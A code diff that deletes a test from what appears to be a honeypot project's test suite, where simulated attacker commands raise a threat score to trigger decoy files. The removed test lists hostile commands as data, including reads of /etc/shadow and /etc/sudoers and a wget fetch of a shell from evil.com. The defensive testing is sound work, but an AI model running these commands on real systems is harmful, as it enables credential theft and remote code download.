@@ -239,33 +239,9 @@ class TestDecoyAccessEvent:
         decoys = [e for e in events if e["event_type"] == "decoy_access"]
         assert decoys[0]["attacker_ip"] == "10.0.0.1"
 
-    def test_dispatcher_emits_decoy_on_planted_file_access(self, log_path):
-        """Drive past threshold, let files get planted, then cat one."""
-        d = _make_dispatcher(log_path)
-        heavy = [
-            "whoami", "uname -a", "cat /etc/passwd", "cat /etc/shadow",
-            "ps aux", "netstat -tulpn", "cat /etc/sudoers", "sudo -l",
-            "find / -perm -4000", "wget http://evil.com/shell",
-        ]
-        for cmd in heavy:
-            _run(d, cmd)
-            if d.session.threat_score >= 51:
-                break
-
-        for _ in range(8):
-            _run(d, "ls")
-
-        planted = list(d._planted_paths)
-        if not planted:
-            pytest.skip("No files planted in this transition")
-
-        target = planted[0]
-        _run(d, f"cat {target}")
-
-        events = _read_events(log_path)
-        decoys = [e for e in events if e["event_type"] == "decoy_access"]
-        assert len(decoys) >= 1
-        assert decoys[0]["path"] == target
+    # (P1 removed persona transitions / file planting, so the former
+    # test_dispatcher_emits_decoy_on_planted_file_access always skipped and was
+    # deleted. log_decoy_access itself is still covered by the two tests above.)
 
     def test_no_decoy_before_escalation(self, log_path):
         """Before any escalation, no decoy_access events should appear."""
